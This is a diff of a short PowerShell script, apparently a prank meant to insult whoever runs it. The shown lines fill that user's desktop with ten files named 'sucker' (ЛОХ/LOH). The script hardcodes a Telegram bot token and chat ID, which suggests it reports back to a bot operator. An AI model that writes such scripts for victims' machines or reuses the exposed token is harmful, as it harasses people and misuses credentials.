@@ -1,11 +1,11 @@
-# ЛОХ скрипт — ручной chat_id
+# ЛОХ скрипт — латиница
 $bot_token = "7602173582:AAGLX9E5Wa0krQAr2Xs3-fznhYPpbwNNMms"
-$chat_id = "-5035885503"  # ВСТАВЬ СЮДА РУЧНО
+$chat_id = "-5035885503"
 
 Start-Sleep -Seconds 2
 
-# 1. Создать 10 файлов "ЛОХ"
-1..10 | ForEach-Object { New-Item -Path "$env:USERPROFILE\Desktop\ЛОХ$_.txt" -ItemType File -Force }
+# 1. Создать 10 файлов "LOH" (латиница, чтобы без ошибок)
+1..10 | ForEach-Object { New-Item -Path "$env:USERPROFILE\Desktop\LOH$_.txt" -ItemType File -Force }
 
 Start-Sleep -Seconds 2
 
